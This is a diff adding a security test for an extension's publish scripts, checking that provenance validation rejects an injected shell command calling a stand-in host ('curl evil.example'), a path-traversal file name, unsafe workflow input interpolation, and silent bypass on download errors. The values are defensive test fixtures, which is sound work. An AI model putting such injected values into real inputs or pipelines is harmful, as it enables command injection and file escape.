@@ -476,4 +476,93 @@ jobs:
             `Expected pip install in publish violation, got: ${JSON.stringify(violations)}`
         );
     });
+
+    test('verify-publish-artifact.js validates provenance against shell/traversal injection and fails closed on transient download errors', () => {
+        // eslint-disable-next-line @typescript-eslint/no-var-requires
+        const publishVerifier = require('../../../scripts/verify-publish-artifact.js');
+        const crypto = require('crypto');
+        const os = require('os');
+
+        // 1. Reject shell metacharacters and path traversal in provenance.tag / vsixName
+        assert.throws(
+            () =>
+                publishVerifier.validateProvenancePayload({
+                    tag: 'v1.9.0"; curl evil.example #',
+                    vsixName: 'gherkin-powertools-1.9.0.vsix',
+                    commit: 'a'.repeat(40),
+                    sha256: 'b'.repeat(64)
+                }),
+            /Invalid provenance\.tag/
+        );
+        assert.throws(
+            () =>
+                publishVerifier.validateProvenancePayload({
+                    tag: 'v1.9.0',
+                    vsixName: '../escape.vsix',
+                    commit: 'a'.repeat(40),
+                    sha256: 'b'.repeat(64)
+                }),
+            /Invalid provenance\.vsixName/
+        );
+
+        // 2. Fail closed when gh release download throws a transient error instead of bypassing clobber protection
+        const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'gpt-publish-sec-'));
+        try {
+            const vsixName = 'gherkin-powertools-1.9.0.vsix';
+            const content = Buffer.from('vsix-bytes-for-test');
+            const sha256 = crypto.createHash('sha256').update(content).digest('hex');
+            const commit = '1'.repeat(40);
+            fs.writeFileSync(path.join(tmpDir, vsixName), content);
+            fs.writeFileSync(
+                path.join(tmpDir, 'provenance.json'),
+                JSON.stringify({ tag: 'v1.9.0', vsixName, commit, sha256 }),
+                'utf8'
+            );
+
+            assert.throws(
+                () =>
+                    publishVerifier.verifyPublishArtifact({
+                        workspaceRoot: tmpDir,
+                        env: { GITHUB_SHA: commit, GH_TOKEN: 'dummy-token' },
+                        execFileSyncFn: (_cmd: string, args: string[]) => {
+                            if (args[1] === 'view') {
+                                return JSON.stringify({ assets: [{ name: vsixName }] });
+                            }
+                            throw Object.assign(new Error('HTTP 502 Bad Gateway'), { stderr: 'HTTP 502 Bad Gateway' });
+                        }
+                    }),
+                /502 Bad Gateway/
+            );
+            assert.strictEqual(
+                fs.existsSync(path.join(tmpDir, 'skip_upload.marker')),
+                false,
+                'Transient download failure must never write skip_upload.marker'
+            );
+        } finally {
+            fs.rmSync(tmpDir, { recursive: true, force: true });
+        }
+
+        // 3. Workflow policy detects direct ${{ inputs.* }} interpolation inside run: scripts
+        const unsafeInputWorkflow = `
+name: Unsafe Inputs
+on:
+  workflow_dispatch:
+    inputs:
+      note:
+        type: string
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Run
+        run: echo "\${{ inputs.note }}"
+`;
+        const inputViolations = workflowPolicy.auditWorkflowContent('.github/workflows/ci.yml', unsafeInputWorkflow);
+        assert.ok(
+            inputViolations.some((v) => v.rule === 'script-injection'),
+            `Expected script-injection violation for direct inputs.* interpolation, got: ${JSON.stringify(inputViolations)}`
+        );
+    });
 });
